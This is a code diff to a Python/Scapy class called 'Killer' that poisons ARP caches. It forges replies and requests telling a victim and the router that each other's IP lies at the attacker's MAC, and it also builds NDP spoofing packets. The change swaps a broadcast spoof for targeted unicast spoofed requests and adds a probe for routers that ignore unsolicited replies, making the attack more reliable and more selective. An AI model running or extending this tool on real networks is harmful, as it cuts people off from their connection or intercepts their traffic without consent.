@@ -83,12 +83,12 @@ class Killer:
                 hwdst=victim.mac,
                 pdst=victim.ip
             )
-            # Broadcast fallback for isolated SSIDs/Bands
-            to_victim_broadcast = Ether(dst=GLOBAL_MAC) / ARP(
+            # Unicast ARP request fallback (never broadcast, to avoid disconnecting other LAN/Wi-Fi devices)
+            to_victim_probe = Ether(dst=victim.mac) / ARP(
                 op=1,
                 psrc=self.router.ip,
                 hwsrc=my_mac,
-                hwdst=GLOBAL_MAC,
+                hwdst=victim.mac,
                 pdst=victim.ip
             )
             # Cheat Router: Tell router that victim's IP is at YOUR MAC
@@ -99,11 +99,19 @@ class Killer:
                 hwdst=self.router.mac,
                 pdst=self.router.ip
             )
+            # Unicast ARP request to router for routers ignoring unsolicited op=2 replies
+            to_router_probe = Ether(dst=self.router.mac) / ARP(
+                op=1,
+                psrc=victim.ip,
+                hwsrc=my_mac,
+                hwdst='00:00:00:00:00:00',
+                pdst=self.router.ip
+            )
             print('to_victim but all in string:')
             print(to_victim.summary())
             print('to_router but all in string:')
             print(to_router.summary())
-            packets.extend([to_victim, to_victim_broadcast, to_router])
+            packets.extend([to_victim, to_victim_probe, to_router, to_router_probe])
 
         ndp_packets = self._build_ndp_packets(victim, my_mac, restore=False)
         packets.extend(ndp_packets)
